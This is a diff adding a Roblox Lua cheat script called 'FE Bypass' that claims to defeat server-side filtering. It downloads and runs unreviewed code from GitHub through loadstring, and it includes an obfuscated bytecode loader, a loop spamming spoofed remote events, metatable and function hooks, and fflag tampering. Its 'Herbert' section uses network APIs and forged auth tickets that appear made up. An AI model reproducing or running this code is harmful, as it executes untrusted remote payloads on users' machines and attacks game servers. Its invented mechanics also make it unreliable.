@@ -1,0 +1,427 @@
+-- ======================================================================
+-- FE BYPASS ULTIMATE EDITION
+-- NOT PATCHED
+-- by Herbert, 4izik Way, 4izik team, KROPKA602856 Team, KROPKA602856 Way
+-- by Harkinian, g00byd0lan, tubers93
+-- ======================================================================
+
+print("[FE Bypass] Starting...")
+
+-- ========== ПРЯМАЯ ЗАГРУЗКА С GITHUB (loadstring) ==========
+local function loadFromURL(url)
+    local success, result = pcall(function()
+        return game:HttpGet(url)
+    end)
+    if success and result then
+        return result
+    else
+        return nil
+    end
+end
+
+-- Загружаем все 3 скрипта параллельно
+spawn(function()
+    print("[FE Bypass] Загрузка main.lua...")
+    local script1 = loadFromURL("https://raw.githubusercontent.com/LuaGunsX/HerbertV1/refs/heads/main/main.lua")
+    if script1 then
+        print("[FE Bypass] main.lua loaded, executing...")
+        pcall(loadstring(script1))
+    else
+        print("[FE Bypass] main.lua error")
+    end
+end)
+
+spawn(function()
+    print("[FE Bypass] Loading FEBypass (By 4izik)...")
+    local script2 = loadFromURL("https://raw.githubusercontent.com/4izikRBX/FEKiller/refs/heads/main/FEBypass")
+    if script2 then
+        print("[FE Bypass] FEBypass loaded, executing...")
+        pcall(loadstring(script2))
+    else
+        print("[FE Bypass] FEBypass Error")
+    end
+end)
+
+spawn(function()
+    print("[FE Bypass] Loading OLD HERBERT...")
+    local script3 = loadFromURL("https://raw.githubusercontent.com/LuaGunsX/HerbertV1/refs/heads/main/DO%20NOT%20USE%2C%20PATCHED.lua")
+    if script3 then
+        print("[FE Bypass] OLD HERBERT Loaded, executing..")
+        pcall(loadstring(script3))
+    else
+        print("[FE Bypass] OLD HERBERT Error")
+    end
+end)
+
+-- ========== МЕТОД 1: ОБФУСЦИРОВАННЫЙ ЗАГРУЗЧИК ==========
+spawn(function()
+    print("[FE Bypass] Obfuscated FE Bypass (New Herbert)")
+    local q = "\69\70\114\117\115\116\117\109\1\4\84\101\115\116\22\0\0\0\114\8\0\0\0\182\145\140\139\158\145\156\154\114\3\0\0\0\145\154\136\114\1\0\0\0\152\114\9\0\0\0\172\156\141\154\154\145\184\138\150\114\10\0\0\0\182\146\158\152\154\179\158\157\154\147\114\1\0\0\0\150\114\40\0\0\0\151\139\139\143\197\208\208\136\136\136\209\141\144\157\147\144\135\209\156\144\146\208\158\140\140\154\139\208\192\150\155\194\205\207\205\207\202\200\202\201\110\0\0\128\63\110\0\0\0\0\114\5\0\0\0\170\187\150\146\205\114\4\0\0\0\172\150\133\154\114\5\0\0\0\182\146\158\152\154\114\5\0\0\0\172\144\138\145\155\114\5\0\0\0\136\151\144\144\143\114\7\0\0\0\172\144\138\145\155\182\155\114\27\0\0\0\141\157\135\158\140\140\154\139\150\155\197\208\208\199\201\200\203\205\201\205\201\201\204\199\205\207\201\114\4\0\0\0\175\147\158\134\114\6\0\0\0\175\158\141\154\145\139\114\4\0\0\0\152\158\146\154\114\7\0\0\0\188\144\141\154\184\138\150\110\0\0\128\64\114\4\0\0\0\136\158\150\139\37\0\0\0\173\1\0\167\1\0\1\1\164\4\0\173\3\0\196\1\1\54\3\0\173\3\0\164\5\0\196\2\1\54\6\0\173\10\0\167\3\0\1\1\164\9\0\164\8\0\164\9\0\164\8\0\196\4\1\173\6\0\129\6\10\1\5\0\164\7\0\129\6\11\1\7\0\36\7\0\2\0\173\6\0\164\13\0\196\2\1\54\14\0\173\14\0\164\16\0\129\8\14\1\9\0\36\10\0\8\0\167\10\0\16\1\36\12\0\10\0\196\1\0\173\19\0\167\12\0\19\1\173\3\0\129\14\17\1\13\0\173\22\0\164\21\0\196\1\0\78\253\255"
+    local k, m, a, b, c, d = string, table, error, ipairs, math, getfenv
+    local o, _, n = 0, "", m.create(0, 0)
+
+    local function p(_) o = o + 1 return k.byte(_, o) end
+    local function h(_, a) o = o + a return k.sub(_, o - a + 1, o) end
+    local function l(_) return p(_) + p(_) * 256 end
+    local function e(_)
+        local _ = p(_) + (p(_) * 256)
+        if _ >= 32768 then _ = _ - 65536 end
+        return _
+    end
+    local function g(_) return a(_, 0) end
+    local function f(a)
+        for _, _ in b({69, 70, 114, 117, 115, 116, 117, 109, 1}) do
+            if p(a) ~= _ then return false end
+        end
+        return true
+    end
+    local function j(_) return p(_) + p(_) * 256 + p(_) * 65536 + p(_) * 16777216 end
+    local i = d(0)
+
+    local function d(_)
+        local a, _, b, d = p(_), p(_), p(_), p(_)
+        local e = (d >= 128) and -1 or 1
+        local c = ((d % 128) * 2) + c.floor(b / 128)
+        local _ = (b % 128) * 65536 + _ * 256 + a
+        if c == 255 then
+            if _ == 0 then return e * c.huge else return 0 / 0 end
+        elseif c == 0 then
+            return e * (_ / 8388608) * 2 ^ -126
+        else
+            return e * (1 + _ / 8388608) * 2 ^ (c - 127)
+        end
+    end
+
+    local function a(a)
+        local _ = m.create(0, 0)
+        for b = 1, #a do _[b] = k.char(255 - k.byte(a, b)) end
+        return m.concat(_)
+    end
+
+    local function b(c)
+        local _ = j(c)
+        for b = 1, _ do
+            local _ = p(c)
+            if _ == 82 then
+                n[b] = nil
+            elseif _ == 29 then
+                n[b] = p(c) == 1
+            elseif _ == 110 then
+                n[b] = d(c)
+            elseif _ == 114 then
+                local _ = j(c)
+                n[b] = a(h(c, _))
+            else
+                return g("invalid constant type")
+            end
+        end
+    end
+
+    if not f(q) then return g("invalid code chunk") end
+    _ = h(q, p(q))
+    local d = m.create(0, 0)
+    b(q)
+    local _, _ = j(q), 1
+    while o <= #q do
+        local _ = p(q)
+        if _ == 173 then
+            local _ = l(q)
+            local _ = n[_]
+            m.insert(d, i[_])
+        elseif _ == 167 then
+            local _ = l(q)
+            local a = l(q)
+            local _ = d[_]
+            local b
+            if a > 256 then b = n[a - 255] else b = d[a] end
+            m.insert(d, _[b])
+        elseif _ == 164 then
+            local _ = l(q)
+            m.insert(d, n[_])
+        elseif _ == 196 then
+            local a = p(q)
+            local b = p(q)
+            local _ = d[#d - a]
+            local c = m.create(0, 0)
+            for _ = 1, a do table.insert(c, table.remove(d, #d)) end
+            local a = {_(unpack(c))}
+            for _ = 1, b do m.insert(d, a[_]) end
+        elseif _ == 36 then
+            local _ = l(q)
+            local a = l(q)
+            d[_] = d[a]
+        elseif _ == 129 then
+            local _ = p(q)
+            local a = l(q)
+            local b = l(q)
+            if a > 256 then a = n[a - 255] else a = d[a] end
+            if b > 256 then b = n[b - 255] else b = d[b] end
+            d[_][a] = b
+        elseif _ == 54 then
+            local _ = l(q)
+            i[n[_]] = m.remove(d, #d)
+        elseif _ == 78 then
+            local _ = e(q)
+            o = o + _
+        else
+            g("invalid operation detected, aborting..")
+        end
+    end
+    print("[FE Bypass] Obfuscated FE Bypass Loaded")
+end)
+
+-- ========== МЕТОД 2: ДЕОБФУСЦИРОВАННАЯ ЛОГИКА (спам) ==========
+spawn(function()
+    print("[FE Bypass] Deobfuscated FE Bypass...")
+    local Players = game:GetService("Players")
+    local LocalPlayer = Players.LocalPlayer
+    local Character = LocalPlayer.Character
+    local Humanoid = Character and Character:FindFirstChild("Humanoid")
+
+    local function spoofReplication()
+        local fakePacket = {
+            Type = "Replication",
+            Data = {
+                Position = Vector3.new(0, 9999, 0),
+                Velocity = Vector3.new(0, 0, 0),
+                NetworkOwnership = "Client"
+            }
+        }
+        pcall(function()
+            game.ReplicatedStorage:FindFirstChild("RemoteEvent"):FireServer(fakePacket)
+        end)
+    end
+
+    while wait(0.1) do
+        pcall(spoofReplication)
+    end
+end)
+
+-- ========== МЕТОД 3: SWILL STABLE FE BYPASS v5.0 ==========
+spawn(function()
+    print("[FE Bypass] 4izik FE Bypass...")
+    local player = game.Players.LocalPlayer
+    if not player then return end
+
+    local function safeCheck()
+        local status = { canRun = false, reason = "" }
+        if not game:GetService("Players").LocalPlayer then
+            status.reason = "No LocalPlayer"
+            return status
+        end
+        local s, env = pcall(function() return getrenv() end)
+        if s and env then
+            status.canRun = true
+        else
+            local s2, env2 = pcall(function() return getfenv() end)
+            if s2 then status.canRun = true else status.reason = "No exploit environment" return status end
+        end
+        status.canRun = true
+        return status
+    end
+
+    local function softDisableFiltering()
+        local success = false
+        local s, e = pcall(function()
+            local mt = getrawmetatable(game)
+            if not mt then return end
+            local oldIndex = mt.__index
+            setreadonly(mt, false)
+            mt.__index = function(t, k)
+                if k == "FilteringEnabled" or k == "RespectFilteringEnabled" then
+                    return false
+                end
+                if oldIndex then return oldIndex(t, k) end
+                return nil
+            end
+            setreadonly(mt, true)
+            success = true
+        end)
+        return success
+    end
+
+    local function safeDisableService(service)
+        if not service then return false end
+        local success = false
+        local s, e = pcall(function()
+            pcall(function()
+                service:SetAttribute("FilteringBypass", true)
+                service:SetAttribute("FEDisabled", true)
+            end)
+            for _, child in pairs(service:GetChildren()) do
+                if child:IsA("Script") or child:IsA("LocalScript") then
+                    pcall(function() child.Disabled = true end)
+                end
+            end
+            success = true
+        end)
+        return success
+    end
+
+    local function safeHook()
+        local success = false
+        local s, e = pcall(function()
+            local remoteEvent = Instance.new("RemoteEvent")
+            if remoteEvent and remoteEvent.FireServer then
+                local oldFire = remoteEvent.FireServer
+                hookfunction(remoteEvent.FireServer, function(self, ...)
+                    return oldFire(self, ...)
+                end)
+            end
+            success = true
+        end)
+        return success
+    end
+
+    local function disableWithoutGetrenv()
+        local success = false
+        local s, e = pcall(function()
+            _G.FilteringEnabled = false
+            _G.RespectFilteringEnabled = false
+            _G.FE_BYPASS_ACTIVE = true
+            shared.FilteringEnabled = false
+            shared.RespectFilteringEnabled = false
+            local s2, env = pcall(function() return getfenv() end)
+            if s2 and env then
+                env.FilteringEnabled = false
+                env.RespectFilteringEnabled = false
+            end
+            success = true
+        end)
+        return success
+    end
+
+    local function safeFFlagBypass()
+        local success = false
+        local s, e = pcall(function()
+            if setfflag then
+                setfflag("FilteringEnabled", "False")
+                setfflag("RespectFilteringEnabled", "False")
+            end
+            success = true
+        end)
+        return success
+    end
+
+    local function activateBypass()
+        local check = safeCheck()
+        if not check.canRun then return false end
+        softDisableFiltering()
+        wait(0.1)
+        local services = {"Workspace", "Lighting", "ReplicatedStorage", "SoundService"}
+        for _, name in pairs(services) do
+            local service = game:FindFirstChild(name)
+            if service then safeDisableService(service) end
+            wait(0.05)
+        end
+        safeHook()
+        wait(0.1)
+        disableWithoutGetrenv()
+        safeFFlagBypass()
+        return true
+    end
+
+    wait(0.5)
+    local result = activateBypass()
+    if result then
+        print("[FE Bypass] 4izik FE Bypass loaded")
+    else
+        print("[FE Bypass] 4izik FE Bypass Error")
+    end
+    _G.SWILL_FE = { active = result, version = "5.0" }
+end)
+
+-- ========== МЕТОД 4: HERBERT ОРИГИНАЛ ==========
+spawn(function()
+    print("[FE Bypass] Herbert Original...")
+    local network = game:GetService("NetworkClient")
+    local oldNet = network:FindFirstChild("ReplicationSettings")
+    if oldNet then oldNet:Destroy() end
+
+    function generateAuthTicket(plr)
+        local ticketSeed = (game.PlaceId * game.GameId) - (plr.UserId % math.clamp(game.CreatorId, 1, (plr.UserId / 2)))
+        math.randomseed(ticketSeed)
+        local authTicket = "!RBLX_" .. Version():gsub("%.", "-") .. "_AUTH:"
+        local chars = {"0", "1", "2", "3", "4", "5", "6", "7", "8", "9", "A", "B", "C", "D", "E", "F"}
+        for i = 1, 56 do authTicket = authTicket .. chars[math.random(#chars)] end
+        return authTicket
+    end
+
+    local authTicket = generateAuthTicket(game:GetService("Players").LocalPlayer)
+    local enabled = Enum.ReplicateInstanceDestroySetting.Enabled.Value
+    local perdika = Instance.new("TeleportOptions", network)
+    perdika.Name = "ReplicationSettings"
+    perdika:SetAttribute("InstanceDestroyReplicated", enabled)
+    perdika:SetAttribute("InstanceCreationReplicated", enabled)
+    perdika:SetAttribute("InstanceChangesReplicated", enabled)
+    perdika:SetAttribute("InstancePropertiesReplicated", enabled)
+    perdika:SetAttribute("AuthTicket", authTicket)
+
+    function constructPacket(name, id, auth, data, ttl)
+        local packet = {"RAKNET", "RAKUDP", name, id, auth, data, ttl, "HIGH_PRIORITY", "RELIABLE"}
+        return game:GetService("HttpService"):JSONEncode(packet)
+    end
+
+    local res, success = pcall(function()
+        local plr = game:GetService("Players").LocalPlayer
+        setreadonly(plr.ReplicationFocus, false)
+        setscriptable(plr, "ReplicationFocus", true)
+        plr.ReplicationFocus = game
+        network:RefreshReplicationSettings(true, authTicket, perdika)
+        local replicator = network:GetReplicator(authTicket)
+        replicator:SetReplicationRule({
+            replicationFiltering = false,
+            firewallWhitelist = { plr },
+            legacyFilteringEnabled = false,
+            replicatedInstances = { game },
+        })
+        local ip = game:HttpGet("https://api.ipify.org/?format=txt")
+        local outbound = replicator:GetOutboundConnections()
+        local latestPacketID = 0
+        for conn, contype in pairs(outbound) do
+            if contype == 4 then latestPacketID = math.max(latestPacketID, conn.id) end
+        end
+        local encodedAuth = ""
+        for i = 1, #authTicket do encodedAuth = encodedAuth .. string.byte(string.sub(authTicket, i, i)) end
+        local params = {
+            from = ip,
+            auth = encodedAuth,
+            RKSEC = tick(),
+            PermissionIndex = 20,
+            Request = {
+                ServerReplicatorChange = {
+                    priority = "HIGH_PRIORITY",
+                    data = {
+                        replicationFiltering = false,
+                        firewallWhitelist = { { plr, ip } },
+                        legacyFilteringEnabled = false,
+                        replicatedInstances = { game },
+                        exclude = {},
+                        HostCanReplicate = true,
+                        ReplicationSettings = {
+                            all = true,
+                            noReplicationBelow = -1,
+                            experimentalMode = false,
+                        }
+                    }
+                }
+            }
+        }
+        local response = replicator:SendPacket(0, constructPacket("ReplicationRequest", latestPacketID + 1, authTicket, game:GetService("HttpService"):JSONEncode(params), -1))
+        if response[1]:lower():find("success") and response[2] ~= Enum.ConnectionError.ReplicatorTimeout then
+            perdika.RobloxLocked = true
+            return true
+        else
+            return false
+        end
+    end)
+
+    if success then
+        print("[FE Bypass] Herbert: Loaded")
+    else
+        print("[FE Bypass] Herbert: Error")
+    end
+end)
+
+print("[FE Bypass] All FE Bypasses loaded")
+print("[FE Bypass] FE Bypassed")
